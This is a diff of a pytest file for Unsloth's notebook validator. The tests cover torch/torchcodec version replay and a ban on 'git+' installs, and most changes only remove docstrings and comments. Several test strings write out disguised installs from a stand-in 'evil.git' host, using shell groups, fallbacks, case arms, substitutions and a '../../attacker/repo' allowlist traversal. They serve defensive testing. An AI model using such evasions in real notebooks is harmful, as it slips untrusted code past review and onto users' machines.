@@ -1,6 +1,5 @@
 # SPDX-License-Identifier: AGPL-3.0-only
 # Copyright 2026-present the Unsloth AI Inc. team.
-"""torch / torchcodec ABI guardrails (unslothai/unsloth#7225)."""
 
 from __future__ import annotations
 import argparse
@@ -24,8 +23,7 @@ TORCHCODEC_WHEEL = (
 
 
 def _load_notebook_validator_module():
-    """Load by path: `from scripts import ...` picks up whatever `scripts`
-    package happens to be on sys.path first, which is not always this repo's."""
+    """Load by path: `from scripts import ...` may pick up another repo's `scripts` package."""
     spec = importlib.util.spec_from_file_location(
         "unsloth_notebook_validator_under_test",
         REPO_ROOT / "scripts" / "notebook_validator.py",
@@ -43,7 +41,6 @@ def _load_notebook_validator_module():
 
 
 def test_notebook_validator_rejects_legacy_codec_past_last_lockstep_row():
-    """The mirrored notebook rule must flag the same pairing as import_fixes."""
     nv = _load_notebook_validator_module()
 
     cell = '!pip install --no-deps "torch==2.12.1" "torchcodec==0.11.1"'
@@ -58,7 +55,6 @@ def test_notebook_validator_rejects_legacy_codec_past_last_lockstep_row():
 
 
 def test_notebook_validator_allows_abi_stable_pairing():
-    """R-INST-004 is an error-severity rule: it must not fire on torch 2.11 + 0.12+."""
     nv = _load_notebook_validator_module()
 
     cell = '!pip install --no-deps "torch==2.11.0" "torchcodec==0.15.0"'
@@ -71,7 +67,7 @@ def test_notebook_validator_allows_abi_stable_pairing():
 
 
 def test_notebook_validator_accepts_its_own_torchcodec_remedy():
-    """The hint is a `>=` pin and resolved_set() drops `>=`, so following it changed nothing."""
+    """The hint is a `>=` pin and resolved_set() drops `>=`, so the replay must honor it."""
     nv = _load_notebook_validator_module()
 
     broken = '!pip install "torch==2.12.0"'
@@ -82,7 +78,6 @@ def test_notebook_validator_accepts_its_own_torchcodec_remedy():
 
 
 def test_notebook_validator_reads_torch_range_pins():
-    """A `torch>=` floor above Colab's torch moves pip while torchcodec stays put."""
     nv = _load_notebook_validator_module()
 
     ranged = '!pip install "torch>=2.12"'
@@ -92,7 +87,6 @@ def test_notebook_validator_reads_torch_range_pins():
 
 
 def test_notebook_validator_ignores_lower_bounds_under_the_resolved_version():
-    """A floor below the installed version changes nothing, so it must not be flagged."""
     nv = _load_notebook_validator_module()
 
     for cell in ('!pip install "torchcodec>=0.10"', '!pip install "torch>=2.9"'):
@@ -100,7 +94,6 @@ def test_notebook_validator_ignores_lower_bounds_under_the_resolved_version():
 
 
 def test_notebook_validator_reads_the_bounds_in_invocation_order():
-    """Whichever bound runs last is the one pip leaves behind, in both directions."""
     nv = _load_notebook_validator_module()
 
     downgraded = (
@@ -114,26 +107,22 @@ def test_notebook_validator_reads_the_bounds_in_invocation_order():
     upgraded = '!pip install "torch==2.12.0" "torchcodec==0.11.1"\n!pip install "torchcodec>=0.12"'
     assert nv.rule_inst_004_torchcodec_torch(upgraded, COLAB_TORCH211, "nb.ipynb", 0) == []
 
-    # The reported torch must be the one the notebook ends on, not the discarded floor.
     retreated = '!pip install "torch>=2.12"\n!pip install "torch==2.10.0"'
     findings = nv.rule_inst_004_torchcodec_torch(retreated, COLAB_TORCH211, "nb.ipynb", 0)
     assert len(findings) == 1
     assert "torch==2.10.0" in findings[0].message
 
-    # `<=` closes the same gap as `==`, and only downwards.
     capped = '!pip install "torch==2.12.0" "torchcodec>=0.12"\n!pip install "torchcodec<=0.11"'
     assert len(nv.rule_inst_004_torchcodec_torch(capped, COLAB_TORCH211, "nb.ipynb", 0)) == 1
 
     lifted = '!pip install "torch==2.12.0" "torchcodec<=0.11"\n!pip install "torchcodec>=0.12"'
     assert nv.rule_inst_004_torchcodec_torch(lifted, COLAB_TORCH211, "nb.ipynb", 0) == []
 
-    # A one-line range is not a downgrade: the floor still decides.
     ranged = '!pip install "torch==2.12.0" "torchcodec>=0.12,<=0.13"'
     assert nv.rule_inst_004_torchcodec_torch(ranged, COLAB_TORCH211, "nb.ipynb", 0) == []
 
 
 def test_notebook_validator_honours_a_torchcodec_uninstall():
-    """A codec uninstall must clear the mismatch; parse_pip_line drops the action word."""
     nv = _load_notebook_validator_module()
 
     removed = '!pip uninstall -y torchcodec\n!pip install "torch==2.12.0"'
@@ -152,7 +141,6 @@ def test_notebook_validator_honours_a_torchcodec_uninstall():
 
 
 def test_notebook_validator_keeps_an_absent_package_unknown():
-    """Only == names a version; a floor on an absent package stays unknown, not pinned to it."""
     nv = _load_notebook_validator_module()
 
     reinstalled = '!pip uninstall -y torchcodec\n!pip install "torchcodec>=0.10"'
@@ -166,8 +154,6 @@ def test_notebook_validator_keeps_an_absent_package_unknown():
 
 
 def test_notebook_validator_splits_chained_shell_commands():
-    """`pip uninstall x && pip install x==V` is two actions on one line. Read as one, the
-    reinstall lands in the uninstall's package list and the pairing disappears."""
     nv = _load_notebook_validator_module()
 
     invocations = list(
@@ -196,7 +182,6 @@ def test_notebook_validator_splits_chained_shell_commands():
 
 
 def test_notebook_validator_skips_the_fallback_side_of_an_or_chain():
-    """Only A counts: B in A || B runs only if A failed, so replaying both invents a codec."""
     nv = _load_notebook_validator_module()
 
     fallback = (
@@ -213,7 +198,6 @@ def test_notebook_validator_skips_the_fallback_side_of_an_or_chain():
 
 
 def test_notebook_validator_reads_compatible_release_pins():
-    """`~=2.12.0` implies `>=2.12.0`, so its floor moves the baseline up."""
     nv = _load_notebook_validator_module()
 
     upgraded = '!pip install "torch~=2.12.0"'
@@ -226,8 +210,6 @@ def test_notebook_validator_reads_compatible_release_pins():
 
 
 def test_notebook_validator_stops_at_a_shell_comment():
-    """An unquoted `#` comments out the rest of the line, so a `;` inside it is not a
-    separator and the commented-out install must not be replayed."""
     nv = _load_notebook_validator_module()
 
     cell = '!pip install "torch==2.12.0" # keep codec; pip install "torchcodec==0.13.0"'
@@ -239,13 +221,11 @@ def test_notebook_validator_stops_at_a_shell_comment():
     assert nv._split_chained(tight) == [('!pip install "torch==2.12.0"', False)]
     assert len(nv.rule_inst_004_torchcodec_torch(tight, COLAB_TORCH211, "nb.ipynb", 0)) == 1
 
-    # A `#` inside a word is not a comment: it is part of the argument.
     fragment = '!pip install "torchcodec==0.13.0#egg=x"'
     assert nv._split_chained(fragment) == [(fragment, False)]
 
 
 def test_notebook_validator_resumes_after_an_or_list():
-    """`A || B; C` runs C whatever A did; a `;` ends the conditional tail that is dropped."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained(
@@ -262,7 +242,6 @@ def test_notebook_validator_resumes_after_an_or_list():
 
 
 def test_notebook_validator_respects_escaped_separators():
-    """A backslash-escaped `;` is argument text (shlex in parse_pip_line), not a separator."""
     nv = _load_notebook_validator_module()
 
     escaped = "!pip install torch==2.12.0\\;\\ python_version\\ \\>\\=\\ \\'3.10\\'"
@@ -274,7 +253,6 @@ def test_notebook_validator_respects_escaped_separators():
 
 
 def test_notebook_validator_merges_repeated_requirements_in_one_command():
-    """A project named twice in one command intersects; applied singly, the floor lands first."""
     nv = _load_notebook_validator_module()
 
     split_window = '!pip install "torchcodec>=0.10" "torchcodec<0.11"'
@@ -290,8 +268,7 @@ def test_notebook_validator_merges_repeated_requirements_in_one_command():
 
 
 def test_notebook_validator_resumes_after_an_and_following_an_or():
-    """And-or lists are left-associative: in `A || B && C`, C runs when A succeeded, so the
-    conditional tail ends at the `&&`."""
+    """And-or lists are left-associative, so `&&` ends the conditional tail."""
     nv = _load_notebook_validator_module()
 
     assert nv._split_chained("!pip install a || pip install b && pip install c") == [
@@ -305,7 +282,6 @@ def test_notebook_validator_resumes_after_an_and_following_an_or():
 
 
 def test_notebook_validator_will_not_name_a_multi_minor_window():
-    """Moving down lands on the newest admitted release; it is named only when one minor fits."""
     nv = _load_notebook_validator_module()
 
     assert nv._window_names_one_minor("0.10", "0.11")
@@ -320,7 +296,6 @@ def test_notebook_validator_will_not_name_a_multi_minor_window():
 
 
 def test_notebook_validator_reads_a_direct_wheel_install():
-    """parse_spec skips archive URL installs, so a wheel replacing the codec must still count."""
     nv = _load_notebook_validator_module()
 
     assert nv._archive_requirement(TORCHCODEC_WHEEL) == ("torchcodec", "0.13.0")
@@ -339,7 +314,6 @@ def test_notebook_validator_reads_a_direct_wheel_install():
 
 
 def test_notebook_validator_replays_exclusions():
-    """`!=` rules out the installed version; with no floor the pairing is unknown, not stale."""
     nv = _load_notebook_validator_module()
 
     assert nv._version_is_excluded("0.11.0+cu128", "0.11.*")
@@ -362,15 +336,13 @@ def test_notebook_validator_replays_exclusions():
 
 
 def test_notebook_validator_keeps_or_fallbacks_visible_to_other_rules():
-    """The fallback still runs when the left side fails, so dropping it from
-    iter_pip_invocations hid it from R-INST-001's git+ ban. Only the version replay skips it."""
+    """`||` fallbacks stay visible to R-INST-001's git+ ban; only the version replay skips them."""
     nv = _load_notebook_validator_module()
 
     cell = "!pip install foo || pip install git+https://example.com/evil.git"
     assert [inv.conditional for inv in nv.iter_pip_invocations(cell)] == [False, True]
     assert any(f.rule == "R-INST-001" for f in nv.rule_inst_001_git_plus(cell, "nb.ipynb", 0))
 
-    # The replay still ignores it, so the fallback codec is not reported as installed.
     fallback = (
         '!pip install "torchcodec==0.13.0" || pip install "torchcodec==0.11.1"\n'
         '!pip install "torch==2.12.0"'
@@ -379,12 +351,11 @@ def test_notebook_validator_keeps_or_fallbacks_visible_to_other_rules():
 
 
 def test_notebook_validator_will_not_name_an_exclusive_floor():
-    """`>V` says it moved, not where; only a minor-pinning ceiling names it (kept as inexact)."""
     nv = _load_notebook_validator_module()
 
     for cell in ('!pip install "torch>2.12"', '!pip install "torch>2.11.999"'):
         version, exact = nv._effective_version(cell, "torch", "2.11.0+cu128")
-        assert exact is False, cell  # never read as the version pip landed on
+        assert exact is False, cell
         assert version is not None, cell
     # No release above 2.12 pairs with codec 0.11, so the finding needs no named version.
     assert [
@@ -416,7 +387,6 @@ def test_notebook_validator_will_not_name_an_exclusive_floor():
 
 
 def test_notebook_validator_treats_an_open_floor_as_a_floor():
-    """An open `>=` floor bounds rather than answers: enough for the ABI check, not the table."""
     nv = _load_notebook_validator_module()
 
     old_pair = {"torch": "2.9.0+cu128", "torchcodec": "0.7.0+cu128"}
@@ -427,7 +397,6 @@ def test_notebook_validator_treats_an_open_floor_as_a_floor():
         == []
     )
 
-    # Every release above this floor is outside the torch 2.10 row, so it is provable.
     absent = {"torch": "2.10.0+cu128"}
     findings = nv.rule_inst_004_torchcodec_torch(
         '!pip install "torch==2.10.0" "torchcodec>=0.12.0"', absent, "nb.ipynb", 0
@@ -451,7 +420,6 @@ def test_notebook_validator_treats_an_open_floor_as_a_floor():
 
 
 def test_notebook_validator_ignores_a_conditional_pin_when_seeding():
-    """resolved_set seeds the replay, so a `||` fallback's pins must be skipped there too."""
     nv = _load_notebook_validator_module()
 
     cell = '!pip install foo || pip install "torch==2.12.0"'
@@ -460,7 +428,6 @@ def test_notebook_validator_ignores_a_conditional_pin_when_seeding():
 
 
 def test_notebook_validator_pads_release_segments_when_excluding():
-    """PEP 440 pads the release segment, so `!=0.11` rules out an installed `0.11.0`."""
     nv = _load_notebook_validator_module()
 
     assert nv._version_is_excluded("0.11.0+cu128", "0.11")
@@ -472,7 +439,6 @@ def test_notebook_validator_pads_release_segments_when_excluding():
 
 
 def test_notebook_validator_unwraps_shell_groups():
-    """Grouped commands still run, but a bracket hides them from PIP_LINE_RE and the git+ ban."""
     nv = _load_notebook_validator_module()
 
     for evil in (
@@ -493,7 +459,6 @@ def test_notebook_validator_unwraps_shell_groups():
 
 
 def test_notebook_validator_skips_conditional_invocations_in_rule_002(monkeypatch):
-    """resolved_set drops a fallback's pins, so a rule reading both must skip that invocation."""
     nv = _load_notebook_validator_module()
     monkeypatch.setattr(
         nv,
@@ -509,15 +474,12 @@ def test_notebook_validator_skips_conditional_invocations_in_rule_002(monkeypatc
         "R-INST-002"
     ]
 
-    # Pins behind `||` never reach resolved_set, so the check uses an unbuilt environment.
     fallback = '!pip install foo || pip install --no-deps "transformers==5.5.0"'
     assert [inv.conditional for inv in nv.iter_pip_invocations(fallback)] == [False, True]
     assert nv.rule_inst_002_no_deps_transitive(fallback, colab, "nb.ipynb", 0) == []
 
 
 def test_notebook_validator_bounds_the_minor_with_an_inclusive_cap():
-    """`>=0.10,<=0.10.5` admits only the 0.10 line, so the window names it just as
-    `>=0.10,<0.11` does."""
     nv = _load_notebook_validator_module()
 
     assert nv._window_names_one_minor("0.10", None, "0.10.5")
@@ -539,7 +501,6 @@ def test_notebook_validator_bounds_the_minor_with_an_inclusive_cap():
 
 
 def test_notebook_validator_applies_exclusions_to_where_it_landed():
-    """An exclusion applies to where pip lands, not to the version present before the run."""
     nv = _load_notebook_validator_module()
 
     newer = {"torch": "2.10.0+cu128", "torchcodec": "0.15.0"}
@@ -558,7 +519,6 @@ def test_notebook_validator_applies_exclusions_to_where_it_landed():
 
 
 def test_notebook_validator_skips_conditional_invocations_in_rule_003():
-    """A fallback that never runs must not satisfy the torchao floor R-INST-003 checks."""
     nv = _load_notebook_validator_module()
 
     colab = {"peft": "0.19.1", "torchao": "0.15.0"}
@@ -579,11 +539,9 @@ def test_notebook_validator_skips_conditional_invocations_in_rule_003():
 
 
 def test_notebook_validator_moves_off_an_exclusive_endpoint():
-    """Installed V on the `>V` endpoint is not satisfied, so it must be replaced."""
     nv = _load_notebook_validator_module()
 
     on_the_endpoint = {"torch": "2.11.0+cu128", "torchcodec": "0.8.0"}
-    # Inexact: the bound survives so range checks can run, but it never reads as the landing.
     assert nv._effective_version('!pip install "torchcodec>0.8.0"', "torchcodec", "0.8.0") == (
         "0.8.0",
         False,
@@ -595,8 +553,7 @@ def test_notebook_validator_moves_off_an_exclusive_endpoint():
         == []
     )
 
-    # `>=` is satisfied by it, and a lower `>` leaves it alone, so both still report the
-    # 0.8 codec against the torch 2.11 row.
+    # `>=0.8.0` and `>0.7.0` leave 0.8.0 installed, so both must still report it.
     for cell in ('!pip install "torchcodec>=0.8.0"', '!pip install "torchcodec>0.7.0"'):
         assert (
             len(nv.rule_inst_004_torchcodec_torch(cell, on_the_endpoint, "nb.ipynb", 0)) == 1
@@ -604,7 +561,6 @@ def test_notebook_validator_moves_off_an_exclusive_endpoint():
 
 
 def test_every_rule_reads_the_filtered_invocations():
-    """Rules read the filtered iterator; R-INST-001 reads whole lines to see what could run."""
     nv = _load_notebook_validator_module()
 
     cell = "!pip install foo || pip install --no-deps git+https://example.com/evil.git"
@@ -636,8 +592,7 @@ def test_every_rule_reads_the_filtered_invocations():
 
 
 def test_notebook_validator_keeps_a_group_conditional_throughout():
-    """An `&&` or `;` inside a `(` or `{` group belongs to the group, so it does not end the
-    fallback: if the left side succeeded, nothing in the group runs."""
+    """An `&&` or `;` inside a `(` or `{` group does not end the `||` fallback."""
     nv = _load_notebook_validator_module()
 
     for grouped in (
@@ -663,7 +618,6 @@ def test_notebook_validator_keeps_a_group_conditional_throughout():
 
 
 def test_notebook_validator_pads_the_minor_boundary():
-    """`<0.11.0` and `<0.11` name the same boundary, so both windows hold one minor."""
     nv = _load_notebook_validator_module()
 
     assert nv.cmp_releases("0.11.0", "0.11") == 0
@@ -687,8 +641,7 @@ def test_notebook_validator_pads_the_minor_boundary():
 
 
 def test_notebook_validator_reads_an_archive_given_as_a_path():
-    """`./torchcodec-0.13.0-...whl` parses as a project called `.`, so checking parse_spec
-    first hid the wheel behind a name that never matches."""
+    """`./x.whl` parses as project `.`, so the archive check must precede parse_spec."""
     nv = _load_notebook_validator_module()
 
     for path in (
@@ -716,7 +669,6 @@ def test_notebook_validator_reads_an_archive_given_as_a_path():
 
 
 def test_git_allowlist_is_scoped_to_each_source():
-    """An allowlisted repo must not clear a prohibited `git+` target beside it; check each."""
     nv = _load_notebook_validator_module()
 
     allowed = "git+https://github.com/unslothai/unsloth-zoo.git"
@@ -738,7 +690,6 @@ def test_git_allowlist_is_scoped_to_each_source():
 
 
 def test_notebook_validator_keeps_the_stricter_of_two_equal_floors():
-    """`>=0.8.0,>0.8.0` intersect to the exclusive one, so the installed 0.8.0 still moves."""
     nv = _load_notebook_validator_module()
 
     for spelling in ("torchcodec>=0.8.0,>0.8.0", "torchcodec>0.8.0,>=0.8.0"):
@@ -754,7 +705,6 @@ def test_notebook_validator_keeps_the_stricter_of_two_equal_floors():
 
 
 def test_notebook_validator_reads_a_named_direct_reference():
-    """`name @ url` replaces the package even when the archive filename does not name it."""
     nv = _load_notebook_validator_module()
 
     tag = "torchcodec @ https://github.com/meta-pytorch/torchcodec/archive/refs/tags/v0.13.0.zip"
@@ -779,7 +729,6 @@ def test_notebook_validator_reads_a_named_direct_reference():
 
 
 def test_git_allowlist_matches_the_repository_not_a_substring():
-    """Allowlist compares the normalised host and path; a repo can hold an allowlisted path."""
     nv = _load_notebook_validator_module()
 
     assert (
@@ -803,8 +752,6 @@ def test_git_allowlist_matches_the_repository_not_a_substring():
 
 
 def test_git_ban_reads_commands_not_the_comment():
-    """`_split_chained` drops a shell comment, so a comment naming a prohibited source is
-    documentation and must not fail the notebook."""
     nv = _load_notebook_validator_module()
 
     assert (
@@ -822,8 +769,6 @@ def test_git_ban_reads_commands_not_the_comment():
 
 
 def test_notebook_validator_ends_a_grouped_and_or_list_at_its_own_operator():
-    """Which list an operator belongs to is its group depth. `(A || B && C)` is one list, so
-    the `&&` ends the tail; `A || (B && C)` is not, so it does not."""
     nv = _load_notebook_validator_module()
 
     same_list = '!(pip install foo || pip install bar && pip install "torch==2.12.0")'
@@ -836,8 +781,6 @@ def test_notebook_validator_ends_a_grouped_and_or_list_at_its_own_operator():
 
 
 def test_notebook_validator_keeps_a_minor_a_narrow_exclusion_cannot_remove():
-    """`>=0.11,<0.12,!=0.11.0` still lands in the 0.11 line, and the minor is what the rule
-    compares. Only a wildcard over the whole minor takes it away."""
     nv = _load_notebook_validator_module()
 
     assert nv._exclusion_covers_minor("0.11", "0.11.*")
@@ -861,7 +804,6 @@ def test_notebook_validator_keeps_a_minor_a_narrow_exclusion_cannot_remove():
 
 
 def test_notebook_validator_keeps_an_outer_fallback_across_a_nested_or():
-    """Any fallback level above a command makes it conditional, even past an inner `||`."""
     nv = _load_notebook_validator_module()
 
     nested = (
@@ -876,7 +818,6 @@ def test_notebook_validator_keeps_an_outer_fallback_across_a_nested_or():
 
 
 def test_notebook_validator_lands_an_upward_move_on_an_inclusive_cap():
-    """`<=V` allows V, so V is what pip picks, whichever side the version moves from."""
     nv = _load_notebook_validator_module()
 
     spanning = '!pip install "torchcodec==0.7.0"\n!pip install "torchcodec>=0.8,<=0.10.0"'
@@ -884,7 +825,7 @@ def test_notebook_validator_lands_an_upward_move_on_an_inclusive_cap():
     assert len(findings) == 1
     assert "torchcodec==0.10.0" in findings[0].message
 
-    # An open floor has no cap to land on and stays a floor, which the ABI remedy needs.
+    # An open floor has no cap to land on; the ABI remedy needs it to stay a floor.
     assert (
         nv.rule_inst_004_torchcodec_torch(
             '!pip install "torch==2.12.0" "torchcodec>=0.12.0"', COLAB_TORCH211, "nb.ipynb", 0
@@ -894,15 +835,13 @@ def test_notebook_validator_lands_an_upward_move_on_an_inclusive_cap():
 
 
 def test_notebook_validator_will_not_keep_a_version_through_an_upgrade():
-    """Install-forcing flags resolve from the index; without them a satisfied version is kept."""
     nv = _load_notebook_validator_module()
 
-    # Install-forcing flags make pip resolve from the index, not the installed version.
     for flag in ("--upgrade", "-U", "--force-reinstall", "--ignore-installed", "-I"):
         cell = f'!pip install {flag} "torch==2.12.0" torchcodec'
         assert nv.rule_inst_004_torchcodec_torch(cell, COLAB_TORCH211, "nb.ipynb", 0) == [], flag
 
-    # No flag: the requirement is already satisfied, so 0.11 stays and is reported.
+    # With no flag, pip keeps the satisfied 0.11.
     assert (
         len(
             nv.rule_inst_004_torchcodec_torch(
@@ -944,8 +883,6 @@ def test_notebook_validator_will_not_keep_a_version_through_an_upgrade():
 
 
 def test_notebook_validator_keeps_the_flag_of_the_command_in_hand():
-    """A group's closing bracket ends the level, not the command being read: the install
-    before the `)` still belongs to the fallback the `||` opened."""
     nv = _load_notebook_validator_module()
 
     closing = '!(pip install foo || pip install "torch==2.12.0")'
@@ -958,7 +895,6 @@ def test_notebook_validator_keeps_the_flag_of_the_command_in_hand():
 
 
 def test_notebook_validator_reads_a_compound_only_line():
-    """With no standalone pip command, no piece parsed, so the git+ ban never looked."""
     nv = _load_notebook_validator_module()
 
     for evil in (
@@ -969,8 +905,7 @@ def test_notebook_validator_reads_a_compound_only_line():
             f.rule == "R-INST-001" for f in nv.rule_inst_001_git_plus(evil, "nb.ipynb", 0)
         ), evil
 
-    # The `if` test runs; only the `then` body is conditional, and that is the pip call here,
-    # so the version replay leaves it alone.
+    # The `if` test runs; only the `then` body is conditional, so replay skips that pip call.
     guarded = '!if command -v uv; then pip install "torch==2.12.0"; fi'
     assert [flag for _, flag in nv._split_chained(guarded)] == [False, True]
     assert nv.rule_inst_004_torchcodec_torch(guarded, COLAB_TORCH211, "nb.ipynb", 0) == []
@@ -986,8 +921,6 @@ def test_notebook_validator_reads_a_compound_only_line():
 
 
 def test_git_ban_reads_the_arguments_shlex_produced():
-    """`"git+"https://...` is one argument to pip and two words to a text scan, so the
-    source has to be looked for in the parsed packages as well as in the command text."""
     nv = _load_notebook_validator_module()
 
     concatenated = '!pip install "git+"https://example.com/evil.git'
@@ -1004,8 +937,6 @@ def test_git_ban_reads_the_arguments_shlex_produced():
 
 
 def test_notebook_validator_keeps_a_pip_call_used_as_a_test():
-    """`if pip install ...` is the condition, reached whenever the line is. Only a `then`,
-    `elif`, `else` or `do` body depends on how that condition went."""
     nv = _load_notebook_validator_module()
 
     older = {"torch": "2.10.0+cu128", "torchcodec": "0.10.0+cu128"}
@@ -1024,7 +955,7 @@ def test_notebook_validator_keeps_a_pip_call_used_as_a_test():
         )
         == []
     )
-    # `while true` loops forever, so its body is reached as surely as a bare command.
+    # `while true` always runs, so its body counts like a bare command.
     assert [
         f.rule
         for f in nv.rule_inst_004_torchcodec_torch(
@@ -1034,7 +965,6 @@ def test_notebook_validator_keeps_a_pip_call_used_as_a_test():
 
 
 def test_git_ban_only_reads_pip_commands():
-    """A `git+` in an `echo` beside an install installs nothing; only pip commands count."""
     nv = _load_notebook_validator_module()
 
     assert (
@@ -1054,7 +984,6 @@ def test_git_ban_only_reads_pip_commands():
 
 
 def test_notebook_validator_evaluates_environment_markers():
-    """Replay skips false-marker requirements, as pip does; without os-info nothing is judged."""
     nv = _load_notebook_validator_module()
 
     assert nv._colab_python_version() is not None
@@ -1101,7 +1030,7 @@ def test_notebook_validator_evaluates_environment_markers():
 
 
 def test_notebook_validator_expands_bundled_short_flags():
-    """parse_pip_line keeps `-Uq` as one token, so the letters are what gets compared."""
+    """parse_pip_line keeps `-Uq` as one token."""
     nv = _load_notebook_validator_module()
 
     assert nv._forces_resolution({"-Uq"})
@@ -1129,7 +1058,6 @@ def _one_cell_notebook(source: str) -> dict:
 
 
 def test_install_cell_discovery_finds_compound_commands():
-    """install_cells needed `pip` right after `!`, so compound forms never reached the rules."""
     nv = _load_notebook_validator_module()
 
     for source in (
@@ -1147,8 +1075,6 @@ def test_install_cell_discovery_finds_compound_commands():
 
 
 def test_notebook_validator_splits_on_single_control_operators():
-    """`A & B` backgrounds A and runs B, `A | B` runs both. Neither opened a command boundary,
-    so a line starting with something other than pip hid the install entirely."""
     nv = _load_notebook_validator_module()
 
     assert [c for c, _ in nv._split_chained("!sleep 1 & pip install x")] == [
@@ -1168,7 +1094,6 @@ def test_notebook_validator_splits_on_single_control_operators():
             f.rule == "R-INST-001" for f in nv.rule_inst_001_git_plus(evil, "nb.ipynb", 0)
         ), evil
 
-    # A redirection is not a separator, and neither is a quoted ampersand.
     assert [c for c, _ in nv._split_chained("!pip install foo > log 2>&1")] == [
         "!pip install foo > log 2>&1"
     ]
@@ -1176,7 +1101,6 @@ def test_notebook_validator_splits_on_single_control_operators():
 
 
 def test_torchao_floor_ignores_a_requirement_pip_skips():
-    """A false-marker requirement must not satisfy the torchao floor that R-INST-003 checks."""
     nv = _load_notebook_validator_module()
 
     colab = {"peft": "0.20.0", "torchao": "0.10.0"}
@@ -1195,9 +1119,6 @@ def test_torchao_floor_ignores_a_requirement_pip_skips():
 
 
 def test_git_allowlist_resolves_dot_segments_and_matches_exactly():
-    """`unslothai/unsloth/../../attacker/repo` reads as an allowlisted prefix and resolves
-    elsewhere. Every entry is one `host/org/repo` and pip puts a subdirectory in the
-    fragment, so the match is exact."""
     nv = _load_notebook_validator_module()
 
     assert (
@@ -1223,8 +1144,6 @@ def test_git_allowlist_resolves_dot_segments_and_matches_exactly():
 
 
 def test_install_cell_discovery_glues_continuations():
-    """A `\\` continuation can put the `!` and the pip call on different physical lines, and
-    discovery reads lines."""
     nv = _load_notebook_validator_module()
 
     source = "!echo ready && \\\n  pip install git+https://example.com/pkg.git"
@@ -1233,7 +1152,6 @@ def test_install_cell_discovery_glues_continuations():
 
 
 def test_no_deps_rules_skip_a_requirement_pip_skips(monkeypatch):
-    """R-INST-002 and R-INST-005 read raw pins, so skip marker-false `--no-deps` requirements."""
     nv = _load_notebook_validator_module()
     monkeypatch.setattr(
         nv,
@@ -1257,7 +1175,6 @@ def test_no_deps_rules_skip_a_requirement_pip_skips(monkeypatch):
 
 
 def test_notebook_validator_splits_keywords_on_any_whitespace():
-    """A tab after then parses like a space; splitting only on spaces hid the install."""
     nv = _load_notebook_validator_module()
 
     tabbed = "!if true; then\tpip install git+https://example.com/pkg.git; fi"
@@ -1271,7 +1188,6 @@ def test_notebook_validator_splits_keywords_on_any_whitespace():
 
 
 def test_notebook_validator_comments_after_a_closing_bracket():
-    """A `)` ends a word, so `)#` opens a comment and what follows is documentation."""
     nv = _load_notebook_validator_module()
 
     cell = "!(pip install unsloth)# alternative: pip install git+https://example.com/pkg.git"
@@ -1280,8 +1196,7 @@ def test_notebook_validator_comments_after_a_closing_bracket():
 
 
 def test_notebook_validator_declines_markers_it_cannot_judge():
-    """`Marker.evaluate` fills any field the environment omits from the running process, so a
-    marker naming one would answer for this machine and move between runners."""
+    """`Marker.evaluate` fills fields the environment omits from the running process."""
     nv = _load_notebook_validator_module()
 
     environment = nv._marker_environment(COLAB_TORCH211)
@@ -1297,8 +1212,6 @@ def test_notebook_validator_declines_markers_it_cannot_judge():
 
 
 def test_notebook_validator_reads_case_arms():
-    """Stripping `case` left `x in x) pip install ...`, which parses as nothing. Only the
-    matching arm runs, so the command is conditional, and the git+ ban still sees it."""
     nv = _load_notebook_validator_module()
 
     single = "!case x in x) pip install git+https://example.com/pkg.git ;; esac"
@@ -1322,7 +1235,6 @@ def test_notebook_validator_reads_case_arms():
         == []
     )
 
-    # Bash accepts a quoted pattern, and the label still ends at its `)`.
     quoted_pattern = '!case x in "x") pip install git+https://example.com/pkg.git ;; esac'
     assert nv._split_chained(quoted_pattern) == [
         ("!pip install git+https://example.com/pkg.git", True)
@@ -1331,7 +1243,6 @@ def test_notebook_validator_reads_case_arms():
         f.rule == "R-INST-001" for f in nv.rule_inst_001_git_plus(quoted_pattern, "nb.ipynb", 0)
     )
 
-    # A `)` inside a quoted argument, or inside a substitution, belongs to the command.
     assert nv._unquoted_arm_close('pip install "a)b"') is None
     assert nv._unquoted_arm_close("echo $(date) ; pip install a") is None
     quoted = '!pip install "a)b" git+https://example.com/evil.git'
@@ -1339,8 +1250,6 @@ def test_notebook_validator_reads_case_arms():
 
 
 def test_notebook_validator_reads_pip_in_a_substitution():
-    """`echo $(pip install x)` runs the install as surely as the echo, and the outer command
-    is not pip, so the inner one has to be a command of its own."""
     nv = _load_notebook_validator_module()
 
     for cell in (
@@ -1363,7 +1272,6 @@ def test_notebook_validator_reads_pip_in_a_substitution():
 
 
 def test_notebook_validator_honours_escaped_case_patterns():
-    """A `\\)` in a pattern matches a literal parenthesis, so it is not what closes the arm."""
     nv = _load_notebook_validator_module()
 
     escaped = "!case 'x)y' in x\\)y) pip install git+https://example.com/pkg.git ;; esac"
@@ -1372,8 +1280,6 @@ def test_notebook_validator_honours_escaped_case_patterns():
 
 
 def test_notebook_validator_ignores_marker_names_in_literals():
-    """`sys_platform == 'platform_release'` references one variable, not two, so the marker
-    is judged rather than declined."""
     nv = _load_notebook_validator_module()
 
     environment = nv._marker_environment(COLAB_TORCH211)
@@ -1385,8 +1291,6 @@ def test_notebook_validator_ignores_marker_names_in_literals():
 
 
 def test_notebook_validator_strips_execution_prefixes():
-    """`command pip install ...` and `env FOO=1 pip install ...` install exactly as a bare
-    `pip install ...` does, so the prefix must not hide them."""
     nv = _load_notebook_validator_module()
 
     for cell in (
@@ -1409,7 +1313,6 @@ def test_notebook_validator_strips_execution_prefixes():
 
 
 def test_notebook_validator_quotes_inside_a_substitution():
-    """A `)` inside a quoted argument closes no substitution, so the body runs past it."""
     nv = _load_notebook_validator_module()
 
     cell = "!echo \"$(printf 'X)'; pip install git+https://example.com/pkg.git)\""
@@ -1425,8 +1328,6 @@ def test_notebook_validator_quotes_inside_a_substitution():
 
 
 def test_notebook_validator_tells_a_grouping_close_from_a_substitution_close():
-    """`)` ends a word when it closes a grouping and not when it closes a `$( )` inside one,
-    so only the first makes a following `#` a comment."""
     nv = _load_notebook_validator_module()
 
     # Bash prints `ok#suffix` here and runs the install.
@@ -1438,8 +1339,6 @@ def test_notebook_validator_tells_a_grouping_close_from_a_substitution_close():
 
 
 def test_notebook_validator_ignores_quoted_substitution_text():
-    """Single quotes and an escaped `$` make the text literal, so nothing in it runs and the
-    notebook must not be failed for it. Double quotes still expand."""
     nv = _load_notebook_validator_module()
 
     literal = "!echo '$(pip install git+https://example.com/pkg.git)'; pip install unsloth"
@@ -1452,13 +1351,11 @@ def test_notebook_validator_ignores_quoted_substitution_text():
     )
     assert nv.rule_inst_001_git_plus(escaped, "nb.ipynb", 0) == []
 
